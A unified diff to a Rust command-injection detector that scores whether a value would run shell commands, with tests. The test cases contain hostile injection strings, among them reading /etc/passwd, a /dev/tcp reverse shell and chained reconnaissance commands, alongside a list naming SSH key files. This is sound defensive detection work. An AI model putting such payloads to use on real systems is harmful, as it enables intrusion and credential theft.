@@ -145,6 +145,36 @@ const SENSITIVE_FILES: &[&str] = &[
     "/root/.ssh/id_rsa",
 ];
 
+/// A command in a value and where it stands.
+struct Found {
+    c: Command,
+    /// the value starts with it
+    at_value_start: bool,
+    /// the number of the segment it starts (between separators)
+    segment: usize,
+    /// the command that starts its segment, not one in backticks inside it
+    main: bool,
+    /// its output goes into a pipe
+    piped: bool,
+    /// only separators and blanks before it
+    leading: bool,
+    /// only separators, blanks, closing brackets or a comment after it
+    last: bool,
+    /// it ends a subshell or substitution
+    closed: bool,
+    /// it has a long flag (`--version`)
+    long_flag: bool,
+}
+
+/// Whether a segment has a long flag (`--version`): prose writes `--` with spaces
+/// around it.
+fn long_flag(segment: &str) -> bool {
+    segment.split_whitespace().any(|w| {
+        w.strip_prefix("--")
+            .is_some_and(|f| f.bytes().next().is_some_and(|b| b.is_ascii_alphabetic()))
+    })
+}
+
 /// A command word as a shell would run it.
 struct Command {
     name: String,
@@ -580,6 +610,12 @@ impl Shell {
         let mut at_command = true;
         // subshells and substitutions open, which a `)` may close
         let mut open = 0usize;
+        // the commands found, segment by segment (`index`)
+        let mut found: Vec<Found> = Vec::new();
+        let mut index = 0usize;
+        // whether all segments so far were blank (with `$` or a backtick) and their
+        // separators `;`, `&`, `|`, `(` or a line break
+        let mut lead = true;
         loop {
             let (raw_segment, after, next) = {
                 let b = rest.as_bytes();
@@ -692,45 +728,117 @@ impl Shell {
                         .filter(|c| c.globbed || (k == 0 && substituted))
                 })
                 .map(|c| (c, false));
-            for (c, at_value_start) in command.map(|c| (c, first)).into_iter().chain(in_backticks) {
-                commands += 1;
-                // a command that reads like one: shell arguments, none at all, or a
-                // name spelt to hide it (not `cat and dog`, `echo of the past`)
-                if c.has_args || c.bare || c.globbed || c.after_empty {
-                    shell_like += 1;
-                }
-                if at_value_start {
-                    at_start = true;
-                } else {
-                    chained = true;
-                }
-                args |= c.has_args;
-                globbed |= c.globbed;
-                glob_file |= c.glob_file;
-                obfuscated |= c.after_empty
-                    || obfuscated_names.contains(&c.name)
-                    || (c.wrapper.as_ref()).is_some_and(|w| obfuscated_names.contains(w));
-                // A sentence may start with a command word ("rm -rf is dangerous") and
-                // user agents list "; java 1.8.0": only a command after a separator,
-                // with shell arguments or on its own (`;sh`), counts as dangerous.
-                dangerous |= !at_value_start
-                    && (c.has_args || c.bare)
-                    && self.dangerous.contains(c.name.as_str());
-                // a long flag too (`--version`): prose writes `--` with spaces around it
-                let long_flag = segment.split_whitespace().any(|w| {
-                    w.strip_prefix("--")
-                        .is_some_and(|f| f.bytes().next().is_some_and(|b| b.is_ascii_alphabetic()))
+            // nothing before the command but separators and blanks (`;id`, `| id`, `$(id)`)
+            let leading = lead;
+            lead = lead
+                && raw_segment
+                    .bytes()
+                    .all(|b| b.is_ascii_whitespace() || b"$`".contains(&b))
+                && after.is_none_or(|a| a.is_ascii_whitespace() || b";&|(".contains(&a));
+            // nothing after it but separators, blanks, closing brackets or a comment
+            // (only read where there is a command: random text has many segments)
+            let last = (command.is_some() || segment.contains('`'))
+                && next.is_none_or(|n| {
+                    let n =
+                        n.trim_start_matches(|c: char| c.is_whitespace() || ";&|)`}".contains(c));
+                    n.is_empty() || n.starts_with('#')
                 });
-                chained_shellish |= !at_value_start && (c.has_args || c.bare || long_flag);
-                wrapped_dangerous |=
-                    c.wrapped && (c.has_args || c.bare) && self.dangerous.contains(c.name.as_str());
+            // its output goes into a pipe (`|`, not `||`)
+            let piped = after == Some(b'|') && !next.is_some_and(|n| n.starts_with('|'));
+            // it ends a subshell or substitution (`(sh)0>/dev/tcp/…`, `x$(id)x`)
+            let closed = after == Some(b')') && ends;
+            if let Some(c) = command {
+                found.push(Found {
+                    c,
+                    at_value_start: first,
+                    segment: index,
+                    main: true,
+                    piped,
+                    leading,
+                    last,
+                    closed,
+                    long_flag: long_flag(segment),
+                });
             }
+            found.extend(in_backticks.map(|(c, _)| Found {
+                c,
+                at_value_start: false,
+                segment: index,
+                main: false,
+                piped: false,
+                leading,
+                last,
+                closed: false,
+                long_flag: false,
+            }));
+            index += 1;
             first = false;
             at_command = next_at_command;
             match next {
                 Some(n) => rest = n,
                 None => break,
             }
+        }
+        // Which commands a shell would run to an attacker's end. A bare command whose
+        // output is piped into something that is not a command (`brand|cat|facet`,
+        // `…|fetch|_load_|…`, fields of a beacon) shows nothing and does nothing; at the
+        // value's end the pipe goes on into the application's own text (`a|id|`).
+        // A command of one or two letters with no shell arguments inside other text
+        // (`…|w|…`, `…;id x7&…` in random characters) is a command only next to another
+        // one (`;id;whoami`), at the value's start (`;ps`, `| id`, `$(id)`), at its end
+        // (`127.0.0.1 | id`) or as the whole of a subshell or substitution
+        // (`(sh)0>/dev/tcp/…`).
+        let short_plain = |f: &Found| {
+            f.main
+                && !f.c.has_args
+                && f.c.name.len() <= 2
+                && !f.c.globbed
+                && !f.c.after_empty
+                && !f.c.wrapped
+                && !obfuscated_names.contains(&f.c.name)
+        };
+        let solid =
+            |f: &Found| !short_plain(f) || f.at_value_start || f.leading || f.last || f.closed;
+        // per segment: 1 = it starts with a command, 2 = one that counts on its own
+        let mut mains = vec![0u8; index + 1];
+        for f in found.iter().filter(|f| f.main) {
+            mains[f.segment] = 1 | if solid(f) { 2 } else { 0 };
+        }
+        let counts = |f: &Found| {
+            let next = mains[f.segment + 1];
+            let before = f.segment.checked_sub(1).map_or(0, |i| mains[i]);
+            let piped_ok = !(f.main && f.c.bare && f.piped) || f.last || next & 1 != 0;
+            let short_ok = solid(f) || (next | before) & 2 != 0;
+            piped_ok && short_ok
+        };
+        for f in found.iter().filter(|f| counts(f)) {
+            let (c, at_value_start, long_flag) = (&f.c, f.at_value_start, f.long_flag);
+            commands += 1;
+            // a command that reads like one: shell arguments, none at all, or a
+            // name spelt to hide it (not `cat and dog`, `echo of the past`)
+            if c.has_args || c.bare || c.globbed || c.after_empty {
+                shell_like += 1;
+            }
+            if at_value_start {
+                at_start = true;
+            } else {
+                chained = true;
+            }
+            args |= c.has_args;
+            globbed |= c.globbed;
+            glob_file |= c.glob_file;
+            obfuscated |= c.after_empty
+                || obfuscated_names.contains(&c.name)
+                || (c.wrapper.as_ref()).is_some_and(|w| obfuscated_names.contains(w));
+            // A sentence may start with a command word ("rm -rf is dangerous") and
+            // user agents list "; java 1.8.0": only a command after a separator,
+            // with shell arguments or on its own (`;sh`), counts as dangerous.
+            dangerous |= !at_value_start
+                && (c.has_args || c.bare)
+                && self.dangerous.contains(c.name.as_str());
+            chained_shellish |= !at_value_start && (c.has_args || c.bare || long_flag);
+            wrapped_dangerous |=
+                c.wrapped && (c.has_args || c.bare) && self.dangerous.contains(c.name.as_str());
         }
         if commands == 0 {
             return out;
@@ -1466,6 +1574,30 @@ mod tests {
             "TypeError: a is undefined\n    at render (<anonymous>:12:34)\n    at <inline>:485:17374\n    at w (app.js:1:200)",
             "q#;a,]r:n/as -x|k%b(6,/nl&8|w.5 3|sh9 ;z;ls <s{b^t",
             "x;cat -q#! /x9{z}",
+        ] {
+            assert!(score(&s, v) < 7.0, "{v}: {:?}", s.scan(v));
+        }
+    }
+
+    #[test]
+    fn bare_and_short_commands_count_where_they_run_to_an_end() {
+        let s = Shell::new();
+        for v in [
+            "x|cat /etc/passwd|base64",
+            "a;(sh)0>/dev/tcp/10.0.0.1/4444",
+            ";w",
+            "x;id;whoami;uname",
+            "x; id; uname -a",
+        ] {
+            assert!(score(&s, v) >= 7.0, "{v}: {:?}", s.scan(v));
+        }
+        // fields of delimited lists and beacons piped into words that are no commands,
+        // and short names between punctuation in random text
+        for v in [
+            "color|cat|size",
+            "shop.example|cc|tabs|cart",
+            "$a=1|1|_load_|-|1700000000000|fetch|9|rm|x|svn|2|fetch|_load_",
+            "k3;w&q9|ab x7;df@z|nl{;pr 5&ul|q",
         ] {
             assert!(score(&s, v) < 7.0, "{v}: {:?}", s.scan(v));
         }
